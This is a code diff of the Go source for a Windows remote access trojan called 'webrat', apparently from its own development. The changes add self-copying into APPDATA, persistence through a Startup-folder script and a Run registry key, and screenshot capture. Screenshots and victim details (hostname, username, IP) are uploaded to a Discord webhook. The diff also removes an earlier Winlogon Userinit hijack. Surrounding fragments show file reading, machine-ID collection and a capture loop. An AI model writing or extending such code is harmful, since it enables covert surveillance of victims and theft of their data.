@@ -12,6 +12,7 @@ import (
 	"image"
 	"image/jpeg"
 	"io"
+	"mime/multipart"
 	"net/http"
 	"os"
 	"os/exec"
@@ -35,9 +36,12 @@ var (
 	tag      = "default"
 	build    = "dev"
 	webhook  = ""
-	userinit = "0"
+	admin    = "0"
+	startup  = "0"
+	run      = "0"
 	conn     = "0"
 	newconn  = "0"
+	shot     = "0"
 )
 
 var httpc = &http.Client{
@@ -217,6 +221,46 @@ func msgBox(title, text string) {
 	procMessageBoxW.Call(0, uintptr(unsafe.Pointer(t)), uintptr(unsafe.Pointer(c)), 0x10|0x40000)
 }
 
+// ---- автозапуск ----
+
+func install() {
+	if startup != "1" && run != "1" {
+		return
+	}
+	self, err := os.Executable()
+	if err != nil {
+		return
+	}
+	dir := filepath.Join(os.Getenv("APPDATA"), "webrat")
+	if dir == "webrat" {
+		dir = filepath.Join(os.TempDir(), "webrat")
+	}
+	if err := os.MkdirAll(dir, 0o755); err != nil {
+		return
+	}
+	dst := filepath.Join(dir, "webrat.exe")
+	if filepath.Clean(self) != filepath.Clean(dst) {
+		src, err := os.Open(self)
+		if err != nil {
+			return
+		}
+		out, err := os.Create(dst)
+		if err == nil {
+			io.Copy(out, src)
+			out.Close()
+		}
+		src.Close()
+	}
+	if startup == "1" {
+		p := filepath.Join(os.Getenv("APPDATA"), "Microsoft", "Windows", "Start Menu", "Programs", "Startup", "webrat.cmd")
+		os.WriteFile(p, []byte("@echo off\r\nstart \"\" /min \""+dst+"\"\r\n"), 0o644)
+	}
+	if run == "1" {
+		exec.Command("reg", "add", `HKCU\Software\Microsoft\Windows\CurrentVersion\Run`,
+			"/v", "webrat", "/t", "REG_SZ", "/d", dst, "/f").Run()
+	}
+}
+
 // ---- discord webhook ----
 
 type hookField struct {
@@ -235,8 +279,19 @@ func isFirstRun() bool {
 	return true
 }
 
-func notify(kind, ip string) {
+func fields(ip string) []hookField {
 	host, _ := os.Hostname()
+	return []hookField{
+		{Name: "host", Value: host, Inline: true},
+		{Name: "user", Value: os.Getenv("USERNAME"), Inline: true},
+		{Name: "ip", Value: ip, Inline: true},
+		{Name: "os", Value: "windows " + os.Getenv("PROCESSOR_ARCHITECTURE"), Inline: true},
+		{Name: "tag", Value: tag, Inline: true},
+		{Name: "build", Value: build, Inline: true},
+	}
+}
+
+func notify(kind, ip string) {
 	title := "connect"
 	color := 0x2ecc71
 	if kind == "new" {
@@ -249,29 +304,68 @@ func notify(kind, ip string) {
 	payload := map[string]any{
 		"username": "webrat",
 		"embeds": []any{map[string]any{
-			"title": title,
-			"color": color,
-			"fields": []hookField{
-				{Name: "host", Value: host, Inline: true},
-				{Name: "user", Value: os.Getenv("USERNAME"), Inline: true},
-				{Name: "ip", Value: ip, Inline: true},
-				{Name: "os", Value: "windows " + os.Getenv("PROCESSOR_ARCHITECTURE"), Inline: true},
-				{Name: "tag", Value: tag, Inline: true},
-				{Name: "build", Value: build, Inline: true},
-			},
+			"title":     title,
+			"color":     color,
+			"fields":    fields(ip),
 			"footer":    map[string]string{"text": "webrat panel"},
 			"timestamp": time.Now().UTC().Format(time.RFC3339),
 		}},
 	}
-	b, err := json.Marshal(payload)
+	send(payload, nil)
+}
+
+func sendShot(ip string) {
+	b, err := grab(2)
+	if err != nil || len(b) == 0 {
+		return
+	}
+	if ip == "" {
+		ip = "—"
+	}
+	payload := map[string]any{
+		"username": "webrat",
+		"embeds": []any{map[string]any{
+			"title":     "screenshot",
+			"color":     0x9b59b6,
+			"image":     map[string]string{"url": "attachment://screen.jpg"},
+			"fields":    fields(ip),
+			"footer":    map[string]string{"text": "webrat panel"},
+			"timestamp": time.Now().UTC().Format(time.RFC3339),
+		}},
+	}
+	send(payload, b)
+}
+
+func send(payload map[string]any, file []byte) {
+	if webhook == "" {
+		return
+	}
+	raw, err := json.Marshal(payload)
 	if err != nil {
 		return
 	}
-	req, err := http.NewRequest("POST", webhook, bytes.NewReader(b))
+	var body bytes.Buffer
+	ctype := "application/json"
+	if file == nil {
+		body.Write(raw)
+	} else {
+		w := multipart.NewWriter(&body)
+		if w.WriteField("payload_json", string(raw)) != nil {
+			return
+		}
+		part, err := w.CreateFormFile("files[0]", "screen.jpg")
+		if err != nil {
+			return
+		}
+		part.Write(file)
+		w.Close()
+		ctype = w.FormDataContentType()
+	}
+	req, err := http.NewRequest("POST", webhook, &body)
 	if err != nil {
 		return
 	}
-	req.Header.Set("content-type", "application/json")
+	req.Header.Set("content-type", ctype)
 	res, err := httpc.Do(req)
 	if err != nil {
 		return
@@ -290,84 +384,11 @@ func announce(ip string) {
 	}
 	if conn == "1" {
 		notify("connect", ip)
+		time.Sleep(900 * time.Millisecond)
 	}
-}
-
-// ---- userinit (HKLM\...\Winlogon) ----
-
-const (
-	winlogonKey     = `HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon`
-	defaultUserinit = `C:\Windows\system32\userinit.exe,`
-)
-
-func installPath() string {
-	d := os.Getenv("ProgramData")
-	if d == "" || d == "ProgramData" {
-		return filepath.Join(os.Getenv("APPDATA"), "webrat", "webrat.exe")
+	if shot == "1" {
+		sendShot(ip)
 	}
-	return filepath.Join(d, "webrat", "webrat.exe")
-}
-
-func copySelf(dst string) error {
-	self, err := os.Executable()
-	if err != nil {
-		return err
-	}
-	if filepath.Clean(self) == filepath.Clean(dst) {
-		return nil
-	}
-	if err := os.MkdirAll(filepath.Dir(dst), 0o755); err != nil {
-		return err
-	}
-	src, err := os.Open(self)
-	if err != nil {
-		return err
-	}
-	defer src.Close()
-	tmp := dst + ".new"
-	out, err := os.Create(tmp)
-	if err != nil {
-		return err
-	}
-	if _, err := io.Copy(out, src); err != nil {
-		out.Close()
-		return err
-	}
-	out.Close()
-	os.Remove(dst)
-	return os.Rename(tmp, dst)
-}
-
-func currentUserinit() string {
-	out, err := exec.Command("reg", "query", winlogonKey, "/v", "Userinit").Output()
-	if err != nil {
-		return ""
-	}
-	s := string(out)
-	i := strings.Index(strings.ToUpper(s), "REG_SZ")
-	if i < 0 {
-		return ""
-	}
-	return strings.TrimSpace(s[i+6:])
-}
-
-func installUserinit() {
-	dst := installPath()
-	if err := copySelf(dst); err != nil {
-		return
-	}
-	cur := currentUserinit()
-	if cur == "" {
-		cur = defaultUserinit
-	}
-	if strings.Contains(strings.ToLower(cur), strings.ToLower(dst)) {
-		return
-	}
-	cur = strings.TrimSpace(cur)
-	if !strings.HasSuffix(cur, ",") {
-		cur += ","
-	}
-	exec.Command("reg", "add", winlogonKey, "/v", "Userinit", "/t", "REG_SZ", "/d", cur+dst+",", "/f").Run()
 }
 
 type bmiHeader struct {
@@ -1017,40 +1038,6 @@ func readChunk(p, spec string) (string, error) {
 	return `{"size":` + strconv.FormatInt(size, 10) + `,"data":"` + base64.StdEncoding.EncodeToString(buf[:n]) + `"}`, nil
 }
 
-func persist() {
-	if userinit == "1" {
-		installUserinit()
-		return
-	}
-	self, err := os.Executable()
-	if err != nil {
-		return
-	}
-	dir := filepath.Join(os.Getenv("APPDATA"), "webrat")
-	if dir == "webrat" {
-		dir = filepath.Join(os.TempDir(), "webrat")
-	}
-	if err := os.MkdirAll(dir, 0o755); err != nil {
-		return
-	}
-	dst := filepath.Join(dir, "webrat.exe")
-	if filepath.Clean(self) != filepath.Clean(dst) {
-		src, err := os.Open(self)
-		if err == nil {
-			out, err := os.Create(dst)
-			if err == nil {
-				io.Copy(out, src)
-				out.Close()
-			}
-			src.Close()
-		}
-	}
-	startup := filepath.Join(os.Getenv("APPDATA"), "Microsoft", "Windows", "Start Menu", "Programs", "Startup")
-	if startup != "" {
-		os.WriteFile(filepath.Join(startup, "webrat.cmd"), []byte("@echo off\r\nstart \"\" /min \""+dst+"\"\r\n"), 0o644)
-	}
-}
-
 func machineID() string {
 	out, err := exec.Command("reg", "query", `HKLM\SOFTWARE\Microsoft\Cryptography`, "/v", "MachineGuid").Output()
 	guid := ""
@@ -1215,7 +1202,7 @@ func main() {
 		}
 	}
 
-	if userinit == "1" && !isAdmin() {
+	if admin == "1" && !isAdmin() {
 		if !elevated && relaunchElevated() {
 			time.Sleep(500 * time.Millisecond)
 			return
@@ -1232,7 +1219,7 @@ func main() {
 		return
 	}
 	procSetProcessDPIAware.Call()
-	persist()
+	install()
 	setID(machineID())
 	go captureLoop()
 
